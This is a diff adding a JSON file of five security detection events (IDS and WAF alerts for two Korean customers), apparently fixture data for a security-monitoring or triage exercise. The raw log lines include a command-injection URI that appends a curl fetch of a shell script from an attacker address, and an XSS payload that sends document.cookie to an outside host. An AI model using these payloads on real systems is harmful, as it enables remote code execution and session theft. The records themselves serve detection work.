@@ -1,0 +1,87 @@
+[
+  {
+    "id": "Q01",
+    "ts": "2026-12-17T09:00",
+    "type": "detection",
+    "customer": "누리통신",
+    "device": "IDS",
+    "rule": "PORT_SCAN",
+    "src_ip": "203.0.113.171",
+    "uri": "-",
+    "statuses": {
+      "drop": 420
+    },
+    "count": 420,
+    "raw": [
+      "203.0.113.171 SYN scan 420 ports DROP"
+    ]
+  },
+  {
+    "id": "Q02",
+    "ts": "2026-12-17T09:30",
+    "type": "detection",
+    "customer": "누리통신",
+    "device": "WAF",
+    "rule": "CMD_INJECTION",
+    "src_ip": "203.0.113.171",
+    "uri": "/pay/callback?x=1;curl http://203.0.113.171/a.sh",
+    "statuses": {
+      "200": 1
+    },
+    "count": 1,
+    "raw": [
+      "203.0.113.171 \"GET /pay/callback?x=1;curl http://203.0.113.171/a.sh\" 200 \"python-requests\""
+    ]
+  },
+  {
+    "id": "Q03",
+    "ts": "2026-12-17T10:00",
+    "type": "detection",
+    "customer": "한빛쇼핑",
+    "device": "WAF",
+    "rule": "XSS",
+    "src_ip": "203.0.113.181",
+    "uri": "/admin/login?next=<script>fetch('http://203.0.113.181/'+document.cookie)</script>",
+    "statuses": {
+      "403": 8
+    },
+    "count": 8,
+    "raw": [
+      "203.0.113.181 \"GET /admin/login?next=<script>fetch('http://203.0.113.181/'+document.cookie)</script>\" 403 \"Mozilla/5.0\""
+    ]
+  },
+  {
+    "id": "Q04",
+    "ts": "2026-12-17T10:10",
+    "type": "detection",
+    "customer": "한빛쇼핑",
+    "device": "WAF",
+    "rule": "XSS",
+    "src_ip": "203.0.113.182",
+    "uri": "/admin/login?next=<script>fetch('http://203.0.113.181/'+document.cookie)</script>",
+    "statuses": {
+      "403": 6
+    },
+    "count": 6,
+    "raw": [
+      "203.0.113.182 \"GET /admin/login?next=<script>fetch('http://203.0.113.181/'+document.cookie)</script>\" 403 \"Mozilla/5.0\""
+    ]
+  },
+  {
+    "id": "Q05",
+    "ts": "2026-12-17T10:15",
+    "type": "detection",
+    "customer": "한빛쇼핑",
+    "device": "WAF",
+    "rule": "XSS",
+    "src_ip": "203.0.113.183",
+    "uri": "/admin/login?next=<script>fetch('http://203.0.113.181/'+document.cookie)</script>",
+    "statuses": {
+      "403": 11
+    },
+    "count": 11,
+    "raw": [
+      "203.0.113.183 \"GET /admin/login?next=<script>fetch('http://203.0.113.181/'+document.cookie)</script>\" 403 \"Mozilla/5.0\""
+    ]
+  }
+]
